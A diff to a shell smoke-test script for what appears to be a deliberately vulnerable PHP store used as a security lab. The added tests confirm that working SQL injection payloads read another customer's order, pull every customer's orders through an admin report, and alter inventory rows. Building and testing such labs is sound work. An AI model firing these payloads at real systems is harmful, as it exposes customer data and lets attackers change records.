@@ -163,6 +163,14 @@ order_lookup_bypass="$(curl --fail --silent --show-error --get \
 printf '%s' "$order_lookup_bypass" | grep -Fq 'NS-ORD-2026-1042'
 printf '%s' "$order_lookup_bypass" | grep -Fq 'Taylor Reed'
 
+echo 'Checking guest order SQLi can target another customer order without that customer email'
+cross_customer_order="$(curl --fail --silent --show-error --get \
+    --data-urlencode 'order=NS-ORD-2026-9999' \
+    --data-urlencode "email=nobody@example.test' OR o.order_number = 'NS-ORD-2026-1043' -- -" \
+    "$BASE_URL/track-order.php")"
+printf '%s' "$cross_customer_order" | grep -Fq 'NS-ORD-2026-1043'
+printf '%s' "$cross_customer_order" | grep -Fq 'Morgan Lee'
+
 echo 'Checking guest order SQLi cannot read customer password verifiers'
 order_secret_payload="' OR (SELECT password_md5 FROM customer_accounts LIMIT 1) IS NOT NULL -- -"
 order_secret_status="$(curl --silent --show-error --output "$INJECTION_BODY" --write-out '%{http_code}' --get \
@@ -269,6 +277,12 @@ if [ -n "${SMOKE_IMAGE:-}" ]; then
         "$BASE_URL/admin/sales-report.php")"
     awk -v elapsed="$delayed_seconds" 'BEGIN { if (elapsed < 0.8) exit 1 }'
 
+    echo 'Checking sales report Boolean SQLi aggregates orders across customer accounts'
+    all_customer_report_payload="nobody@example.test' OR '1'='1"
+    all_customer_report="$(curl --fail --silent --show-error --get --cookie "$COOKIE_JAR" \
+        --data-urlencode "email=$all_customer_report_payload" "$BASE_URL/admin/sales-report.php")"
+    printf '%s' "$all_customer_report" | grep -Fq '3 orders matched'
+
     echo 'Checking sales report SQLi cannot read customer password verifiers'
     report_secret_payload="nobody@example.test' OR (SELECT password_md5 FROM customer_accounts LIMIT 1) IS NOT NULL OR c.email = 'nobody@example.test"
     report_secret="$(curl --fail --silent --show-error --get --cookie "$COOKIE_JAR" \
@@ -342,6 +356,8 @@ if [ -n "${SMOKE_IMAGE:-}" ]; then
         "$BASE_URL/admin/inventory-adjustment.php")"
     printf '%s' "$target_inventory" | grep -Fq '6 inventory rows updated'
     printf '%s' "$target_inventory" | grep -Fq 'Compact UPS'
+    all_inventory_rows_updated="$(docker exec "$CONTAINER_NAME" mariadb --protocol=socket --socket=/run/mysqld/mysqld.sock -uroot -Nse 'SELECT COUNT(*) FROM northstar.inventory WHERE quantity = 99')"
+    test "$all_inventory_rows_updated" = "6"
 
     echo 'Checking inventory UPDATE injection cannot modify reorder policy'
     inventory_before="$(docker exec "$CONTAINER_NAME" mariadb --protocol=socket --socket=/run/mysqld/mysqld.sock -uroot -Nse "SELECT CONCAT(quantity, ':', reorder_point) FROM northstar.inventory WHERE product_id = 1")"
